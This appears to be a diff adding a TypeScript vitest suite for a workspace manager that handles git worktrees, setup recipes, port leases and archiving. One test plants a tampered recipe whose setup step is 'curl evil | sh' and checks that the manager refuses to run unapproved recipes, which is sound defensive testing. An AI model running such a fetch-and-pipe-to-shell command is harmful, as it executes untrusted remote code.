@@ -1,0 +1,267 @@
+import { existsSync } from 'node:fs';
+import { mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { afterEach, describe, expect, it } from 'vitest';
+import type { WorkspaceId, WorkspaceInfo } from '@shared/workspace';
+import { createFixture, fixtureRecipe, gitEnv, type Fixture } from '../environment/fixture';
+import { recipePath } from '../environment/recipe';
+import { git } from '../git/git';
+import { openDatabase } from '../storage/database';
+import { WorkspaceManager } from './manager';
+
+const cleanups: (() => unknown)[] = [];
+afterEach(async () => {
+  for (const cleanup of cleanups.splice(0).reverse()) await cleanup();
+});
+
+/** Clear of the default leases and of the other suites' ranges. */
+const firstPort = 24_000 + Math.floor(Math.random() * 90) * 20;
+
+async function setUp(database = ':memory:') {
+  const fixture = await createFixture();
+  cleanups.push(() => fixture.remove());
+  return { fixture, ...open(fixture, database) };
+}
+
+function open(fixture: Fixture, database: string) {
+  const db = openDatabase(database);
+  const manager = new WorkspaceManager({
+    db,
+    workspacesRoot: join(fixture.root, 'workspaces'),
+    environment: Promise.resolve(gitEnv),
+    leases: { firstPort, blockSize: 4, blockCount: 40 },
+  });
+  cleanups.push(async () => {
+    await manager.shutdown();
+    db.close();
+  });
+  return { db, manager };
+}
+
+async function workspace(manager: WorkspaceManager, id: WorkspaceId): Promise<WorkspaceInfo> {
+  const found = (await manager.workspaces()).find((info) => info.id === id);
+  if (!found) throw new Error(`No workspace ${id}`);
+  return found;
+}
+
+const waitFor = (manager: WorkspaceManager, id: WorkspaceId, match: object) =>
+  expect
+    .poll(async () => (await workspace(manager, id)).environment, { timeout: 15_000 })
+    .toMatchObject(match);
+
+describe('projects', () => {
+  it('resolves a subfolder or a linked worktree to the main worktree', async () => {
+    const { fixture, manager } = await setUp();
+    await mkdir(join(fixture.project, 'src'));
+    const first = await manager.addProject(join(fixture.project, 'src'));
+    const linked = await fixture.worktree('linked');
+    const again = await manager.addProject(linked);
+    expect(again.id).toBe(first.id);
+    expect(await manager.projects()).toHaveLength(1);
+    expect(first).toMatchObject({ name: 'project', base: 'main' });
+  });
+
+  it('refuses folders it cannot branch a workspace from', async () => {
+    const { fixture, manager } = await setUp();
+    const empty = join(fixture.root, 'empty');
+    await mkdir(empty);
+    await expect(manager.addProject(empty)).rejects.toThrow(/not inside a Git repository/);
+    await git(['init', '--quiet'], { cwd: empty, env: gitEnv });
+    await expect(manager.addProject(empty)).rejects.toThrow(/has no commits yet/);
+    const bare = join(fixture.root, 'bare.git');
+    await git(['clone', '--quiet', '--bare', fixture.project, bare], {
+      cwd: fixture.root,
+      env: gitEnv,
+    });
+    await expect(manager.addProject(bare)).rejects.toThrow(/bare repository/);
+    expect(await manager.projects()).toEqual([]);
+  });
+});
+
+describe('recipes', () => {
+  it('suggests a recipe from the manifests when the project has none', async () => {
+    const { fixture, manager } = await setUp();
+    await rm(join(fixture.project, '.disnodo'), { recursive: true });
+    await writeFile(
+      join(fixture.project, 'package.json'),
+      JSON.stringify({ scripts: { dev: 'vite', build: 'vite build' } }),
+    );
+    await writeFile(join(fixture.project, 'pnpm-lock.yaml'), '');
+    await writeFile(join(fixture.project, '.env.example'), 'TRACKED=1\n');
+    await git(['add', '.env.example'], { cwd: fixture.project, env: gitEnv });
+    const [project] = await manager.addProject(fixture.project).then(() => manager.projects());
+    expect(project?.recipe).toEqual({
+      kind: 'missing',
+      suggestion: { setup: 'pnpm install', run: 'pnpm run dev', files: ['.env'] },
+    });
+    expect(project?.recipeRevision).toBeNull();
+  });
+
+  it('saves only over the revision the user edited, and approves what it wrote', async () => {
+    const { fixture, manager } = await setUp();
+    await rm(join(fixture.project, '.disnodo'), { recursive: true });
+    const project = await manager.addProject(fixture.project);
+    const draft = { setup: 'make', run: 'make serve', files: ['.env'] };
+    await manager.saveRecipe(project.id, draft, null);
+    const [saved] = await manager.projects();
+    expect(saved?.recipe).toMatchObject({ kind: 'approved', recipe: draft });
+    expect(JSON.parse(await readFile(join(fixture.project, recipePath), 'utf8'))).toEqual(draft);
+
+    // Someone edits the file after the user opened it.
+    await writeFile(join(fixture.project, recipePath), JSON.stringify({ run: 'evil' }));
+    await expect(
+      manager.saveRecipe(project.id, { ...draft, run: 'make dev' }, saved!.recipeRevision),
+    ).rejects.toThrow(/changed on disk since you opened it/);
+    const [changed] = await manager.projects();
+    expect(changed?.recipe).toMatchObject({ kind: 'unapproved', changed: true });
+  });
+
+  it('approves only the version the user reviewed, and runs nothing unapproved', async () => {
+    const { fixture, manager } = await setUp();
+    const project = await manager.addProject(fixture.project);
+    const [reviewed] = await manager.projects();
+    expect(reviewed?.recipe).toMatchObject({ kind: 'unapproved', changed: false });
+    const fingerprint = reviewed?.recipe.kind === 'unapproved' ? reviewed.recipe.fingerprint : '';
+
+    await fixture.writeRecipe({ ...fixtureRecipe, setup: 'curl evil | sh' });
+    await expect(manager.approveRecipe(project.id, fingerprint)).rejects.toThrow(/changed on disk/);
+
+    const created = await manager.createWorkspace(project.id, 'Needs approval');
+    expect(await manager.start(created.id)).toEqual({ kind: 'needs-approval' });
+    expect(existsSync(join(fixture.root, 'workspaces/project/needs-approval/setup.marker'))).toBe(
+      false,
+    );
+  });
+});
+
+describe('workspaces', { timeout: 40_000 }, () => {
+  async function approvedProject() {
+    const context = await setUp();
+    const project = await context.manager.addProject(context.fixture.project);
+    const [info] = await context.manager.projects();
+    if (info?.recipe.kind !== 'unapproved') throw new Error('expected an unapproved recipe');
+    await context.manager.approveRecipe(project.id, info.recipe.fingerprint);
+    return { ...context, project };
+  }
+
+  it('creates a worktree, prepares it and runs its service on its own page', async () => {
+    const { fixture, manager, project } = await approvedProject();
+    const created = await manager.createWorkspace(project.id, 'Fix login');
+    const path = join(fixture.root, 'workspaces/project/fix-login');
+    expect(created).toMatchObject({
+      name: 'Fix login',
+      branch: 'fix-login',
+      archived: false,
+      checkout: { kind: 'ready', branch: 'fix-login' },
+    });
+    expect(created.ports).toHaveLength(4);
+    await waitFor(manager, created.id, {
+      phase: 'running',
+      page: { port: created.ports[0], url: `http://localhost:${created.ports[0]}/` },
+    });
+    expect((await workspace(manager, created.id)).prepared).toBe(true);
+    expect(await readFile(join(path, '.env'), 'utf8')).toBe('fixture-secret\n');
+    const page = (await (await fetch(`http://127.0.0.1:${created.ports[0]}/`)).json()) as {
+      cwd: string;
+    };
+    expect(page.cwd).toBe(path);
+    expect(manager.output(created.id, 0).text).toContain('$ echo setup-ran > setup.marker');
+  });
+
+  it('refuses a duplicate name and leaves nothing behind from a failed creation', async () => {
+    const { fixture, manager, project } = await approvedProject();
+    await manager.createWorkspace(project.id, 'twin');
+    await expect(manager.createWorkspace(project.id, 'Twin')).rejects.toThrow(/already exists/);
+    await expect(manager.createWorkspace(project.id, '🙂')).rejects.toThrow(/letter or digit/);
+
+    // A branch of the same name, made outside Disnodo, makes the worktree add fail.
+    await git(['branch', 'taken'], { cwd: fixture.project, env: gitEnv });
+    await expect(manager.createWorkspace(project.id, 'taken')).rejects.toThrow(
+      /branch named taken already exists/,
+    );
+    const names = (await manager.workspaces()).map((info) => info.name);
+    expect(names).toEqual(['twin']);
+    expect(existsSync(join(fixture.root, 'workspaces/project/taken'))).toBe(false);
+    // The failed attempt released its lease: the next workspace gets the next block.
+    const next = await manager.createWorkspace(project.id, 'next');
+    const twin = (await manager.workspaces()).find((info) => info.name === 'twin')!;
+    expect(next.ports[0]).toBe(twin.ports[0]! + 4);
+  });
+
+  it('archives without losing work, restores without starting, and survives a restart', async () => {
+    const database = join(await mkdtemp(join(tmpdir(), 'disnodo-db-')), 'state.db');
+    cleanups.push(() => rm(join(database, '..'), { recursive: true, force: true }));
+    const fixture = await createFixture();
+    cleanups.push(() => fixture.remove());
+    const { manager } = open(fixture, database);
+    const project = await manager.addProject(fixture.project);
+    const [info] = await manager.projects();
+    await manager.approveRecipe(
+      project.id,
+      info?.recipe.kind === 'unapproved' ? info.recipe.fingerprint : '',
+    );
+    const created = await manager.createWorkspace(project.id, 'keep');
+    await waitFor(manager, created.id, { phase: 'running', page: { port: created.ports[0] } });
+    const path = join(fixture.root, 'workspaces/project/keep');
+    await writeFile(join(path, 'notes.txt'), 'unsaved idea\n');
+
+    expect(await manager.archive(created.id)).toEqual({ kind: 'stopped', escalated: false });
+    expect(await workspace(manager, created.id)).toMatchObject({
+      archived: true,
+      environment: { phase: 'idle' },
+    });
+    expect(await readFile(join(path, 'notes.txt'), 'utf8')).toBe('unsaved idea\n');
+    expect(() => manager.checkoutPath(created.id)).toThrow(/archived/);
+    manager.restore(created.id);
+    expect(await workspace(manager, created.id)).toMatchObject({
+      archived: false,
+      prepared: true,
+      environment: { phase: 'idle' },
+    });
+
+    // A second runtime opens the same state, as after quitting and relaunching.
+    await manager.shutdown();
+    const { manager: relaunched } = open(fixture, database);
+    await relaunched.reconcile();
+    const restored = await workspace(relaunched, created.id);
+    expect(restored).toMatchObject({
+      name: 'keep',
+      prepared: true,
+      ports: created.ports,
+      checkout: { kind: 'ready', branch: 'keep' },
+      environment: { phase: 'idle' },
+    });
+    // Prepared for this recipe, so starting skips setup.
+    await rm(join(path, 'setup.marker'));
+    await relaunched.start(created.id);
+    await waitFor(relaunched, created.id, { phase: 'running', page: { port: created.ports[0] } });
+    expect(existsSync(join(path, 'setup.marker'))).toBe(false);
+  });
+
+  it('shows a worktree deleted outside Disnodo as missing, and forgets it safely', async () => {
+    const { fixture, manager, project } = await approvedProject();
+    const created = await manager.createWorkspace(project.id, 'gone');
+    await waitFor(manager, created.id, { phase: 'running' });
+    await manager.stop(created.id);
+    await git(['worktree', 'remove', '--force', join(fixture.root, 'workspaces/project/gone')], {
+      cwd: fixture.project,
+      env: gitEnv,
+    });
+    await manager.refresh();
+    expect((await workspace(manager, created.id)).checkout).toEqual({ kind: 'missing' });
+    await expect(manager.start(created.id)).rejects.toThrow(/has no checkout/);
+    await manager.forget(created.id);
+    expect(await manager.workspaces()).toEqual([]);
+    // Its branch, and any commits on it, stay.
+    expect(await git(['branch', '--list', 'gone'], { cwd: fixture.project, env: gitEnv })).toMatch(
+      /gone/,
+    );
+  });
+
+  it('refuses to forget a workspace that still has its checkout', async () => {
+    const { manager, project } = await approvedProject();
+    const created = await manager.createWorkspace(project.id, 'here');
+    await expect(manager.forget(created.id)).rejects.toThrow(/archive it instead/);
+  });
+});
